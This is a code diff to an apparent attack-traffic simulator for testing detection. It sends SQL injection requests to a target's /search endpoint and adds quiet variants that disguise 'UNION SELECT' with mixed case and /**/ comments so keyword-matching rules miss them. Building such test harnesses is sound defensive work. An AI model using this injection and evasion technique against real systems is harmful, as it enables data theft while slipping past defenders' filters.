@@ -46,10 +46,15 @@ PLAIN_INJECTION = [
 ]
 
 
-def _encoded(payload):
-    """Rewrite a payload so it still works but avoids the plain words."""
-    swapped = payload.replace("UNION SELECT", "UniOn/**/SeLeCt").replace(" -- ", "-- ")
-    return quote(swapped)
+def _reworded(payload):
+    """Reword a payload so it still runs but avoids the plain keywords.
+
+    SQLite keywords ignore case, and /**/ counts as whitespace, so this reads the
+    same data as the plain payload while a rule that greps for "UNION SELECT"
+    no longer matches. The result is still plain text: the single quote() in
+    sql_injection does the one round of URL-encoding the server expects.
+    """
+    return payload.replace("UNION SELECT", "UniOn/**/SeLeCt").replace(" -- ", "-- ")
 
 
 def port_scan(targets, rng, version):
@@ -92,17 +97,20 @@ def sql_injection(targets, rng, version):
     payloads = list(PLAIN_INJECTION)
     rng.shuffle(payloads)
     gap = 0.0 if version == LOUD else rng.uniform(15, 40)
-    stolen = 0
+    answered = 0
     for payload in payloads:
-        text = payload if version == LOUD else _encoded(payload)
-        status, length = wire.http_request(
+        text = payload if version == LOUD else _reworded(payload)
+        status, _ = wire.http_request(
             targets.web_ip, targets.web_name, f"/search?q={quote(text, safe='')}"
         )
-        if status == 200 and length > 0:
-            stolen += 1
+        # The server answers 200 whether or not a payload reads extra rows. We
+        # cannot tell from here which ones leaked without knowing the secret, so
+        # we only record that the request was sent and answered. The test checks
+        # that the payloads really read data.
+        answered += status == 200
         if gap:
             wire.sleep(gap)
-    return {"requests": len(payloads), "style": version, "hits": stolen, "dest_ports": [80]}
+    return {"requests": len(payloads), "style": version, "answered": answered, "dest_ports": [80]}
 
 
 def page_discovery(targets, rng, version):
